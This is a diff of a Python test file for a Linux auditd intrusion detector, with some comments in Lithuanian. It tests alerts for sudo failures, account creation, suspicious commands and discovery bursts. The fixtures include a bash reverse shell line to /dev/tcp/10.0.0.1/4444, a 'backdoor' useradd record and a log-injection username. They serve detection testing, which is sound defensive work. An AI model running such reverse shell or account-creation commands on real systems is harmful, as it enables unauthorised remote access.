@@ -24,11 +24,9 @@ class FakeLoki:
         return self._lines[:limit]
 
 
-def _check(lines, **kw):
-    return LinuxEndpointRuleDetector(FakeLoki(lines)).check(now=T0, **kw)
+def _check(lines):
+    return LinuxEndpointRuleDetector(FakeLoki(lines)).check(now=T0)
 
-
-# -- Parser ------------------------------------------------------------------
 
 def test_parse_execve_joins_args():
     ev = parse_audit('type=EXECVE msg=audit(1699.1:9): argc=2 a0="bash" a1="-i"')
@@ -42,23 +40,25 @@ def test_parse_quoted_fields():
 
 def test_parse_non_audit_line():
     assert parse_audit("just a plain log line") is None
+    assert parse_audit("type=EXECVE " + "a" * 20_000) is None   # tokių ilgų eilučių auditd nerašo
+    # SSH naudotojo vardą parenka besijungiantis asmuo, todėl „type=“ jame dar nėra auditd įrašas.
+    assert parse_audit("2026-10-27T09:00:00+00:00 web-01 auth.info sshd[812]: "
+                       "Invalid user type=EXECVE a0=bash a1=-i from 203.0.113.9 port 4022") is None
 
 
-# -- Sudo/su failures --------------------------------------------------------
-
-def _sudo_fail(acct="root"):
-    return f'type=USER_AUTH msg=audit(1:1): pid=1 uid=1000 acct="{acct}" exe="/usr/bin/sudo" res=failed'
+SUDO_FAILURE = 'type=USER_AUTH msg=audit(1:1): pid=1 uid=1000 acct="root" exe="/usr/bin/sudo" res=failed'
 
 
 def test_sudo_failures_threshold():
-    a = _check([_sudo_fail() for _ in range(3)])
+    a = _check([SUDO_FAILURE] * 3 + [SUDO_FAILURE.replace('"root"', '"ona"')] * 3)
     assert a[0].alert_type == "linux_sudo_auth_failure"
     assert a[0].attack_techniques == ["T1548.003"]
     assert a[0].details["attempts"] == 3
+    assert [x.details["key"] for x in a] == ["root", "ona"]   # skirtingų paskyrų įspėjimai nenuslopinami
 
 
 def test_sudo_failures_below_threshold_silent():
-    assert _check([_sudo_fail() for _ in range(2)]) == []
+    assert _check([SUDO_FAILURE] * 2) == []
 
 
 def test_successful_sudo_ignored():
@@ -66,16 +66,12 @@ def test_successful_sudo_ignored():
     assert _check([ok, ok, ok]) == []
 
 
-# -- Account creation --------------------------------------------------------
-
 def test_account_created():
     line = 'type=ADD_USER msg=audit(1:2): acct="backdoor" exe="/usr/sbin/useradd" res=success'
     a = _check([line])
     assert a[0].alert_type == "linux_account_created"
     assert a[0].attack_techniques == ["T1136.001"]
 
-
-# -- Suspicious execve -------------------------------------------------------
 
 def test_reverse_shell_detected():
     line = 'type=EXECVE msg=audit(1:3): argc=3 a0="bash" a1="-i" a2=">&/dev/tcp/10.0.0.1/4444"'
@@ -126,8 +122,7 @@ def test_query_reads_agent_and_syslog_paths_only_rule_record_types():
     assert loki.query.endswith('|~ "type=(USER_AUTH|USER_LOGIN|ADD_USER|USER_MGMT|EXECVE) "')
 
 
-# -- Tikri auditd įrašai: audit.log ir persiųsti per rsyslog -> syslog-ng ------
-
+# Tikri auditd įrašai: testuojami tokie, kokie yra audit.log, ir persiųsti per rsyslog į syslog-ng.
 # Userspace įrašai (PAM, shadow-utils) laukus apgaubia msg='...'; EXECVE yra branduolio įrašas be jo.
 REAL_SUDO_FAILURE = (
     "type=USER_AUTH msg=audit(1729501234.567:812): pid=4242 uid=1000 auid=1000 ses=3 subj=unconfined "
@@ -159,6 +154,9 @@ def test_parse_real_record_strips_msg_wrapper_quotes():
     ev = parse_audit(REAL_SUDO_FAILURE)
     assert ev.fields["res"] == "failed" and ev.fields["op"] == "PAM:authentication"
     assert ev.fields["acct"] == "root" and ev.fields["exe"] == "/usr/bin/sudo"
+    # „node=“ prideda auditd (name_format = hostname), o tarpą pradžioje palieka rsyslog RFC 5424 formatu.
+    with_node = parse_audit(_via_syslog(" node=web-01 " + REAL_SUDO_FAILURE))
+    assert (with_node.type, with_node.fields["acct"]) == ("USER_AUTH", "root")
 
 
 @pytest.mark.parametrize("job, form", ROUTES)
@@ -166,7 +164,7 @@ def test_real_sudo_failures_detected(job, form):
     alerts = _check_real([REAL_SUDO_FAILURE] * 3, job, form)
     assert [a.alert_type for a in alerts] == ["linux_sudo_auth_failure"]
     assert alerts[0].source_host == "web-01"
-    assert alerts[0].details == {"attempts": 3, "account": "root"}
+    assert alerts[0].details == {"attempts": 3, "account": "root", "key": "root"}
 
 
 @pytest.mark.parametrize("job, form", ROUTES)
@@ -189,8 +187,6 @@ def test_type_filter_matches_records_after_syslog_header(record):
     assert re.search(pattern, record) and re.search(pattern, _via_syslog(record))
 
 
-# -- Discovery burst ---------------------------------------------------------
-
 def test_discovery_burst_detected():
     cmds = ["whoami", "id", "uname", "netstat"]
     lines = [f'type=EXECVE msg=audit(1:{i}): argc=1 a0="{c}"' for i, c in enumerate(cmds)]
@@ -202,8 +198,6 @@ def test_discovery_burst_below_threshold_silent():
     lines = [f'type=EXECVE msg=audit(1:{i}): argc=1 a0="{c}"' for i, c in enumerate(["whoami", "id"])]
     assert [x for x in _check(lines) if x.alert_type == "linux_discovery_burst"] == []
 
-
-# -- Katalogas ---------------------------------------------------------------
 
 def test_linux_alert_types_in_catalog():
     for t in ("linux_sudo_auth_failure", "linux_account_created", "linux_suspicious_execve",
